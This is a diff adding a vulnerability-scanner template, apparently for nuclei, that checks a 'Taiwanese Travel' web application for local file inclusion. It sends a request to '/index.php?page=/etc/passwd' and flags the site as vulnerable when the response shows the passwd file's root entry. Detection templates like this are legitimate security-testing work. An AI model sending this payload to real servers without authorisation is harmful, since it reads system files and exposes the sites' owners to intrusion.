@@ -1,0 +1,31 @@
+id: taiwanese-travel-lfi
+name: Taiwanese Travel - Local File Inclusion
+author: r3Y3r53
+severity: high
+description: The vulnerability in '/index.php?page=' allows for Local File Inclusion (LFI), granting attackers the ability to include and potentially execute files on the server, compromising the application's security
+tags:
+- lfi
+- unauth
+- taiwanese
+- vuln
+- nuclei
+references:
+- https://www.exploitalert.com/view-details.html?id=35607
+info:
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /index.php?page=/etc/passwd
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: regex
+    regex:
+    - (?-ms:root:x:0:0:)
+  - type: word
+    words:
+    - travel
+  - type: status
+    status:
+    - 200
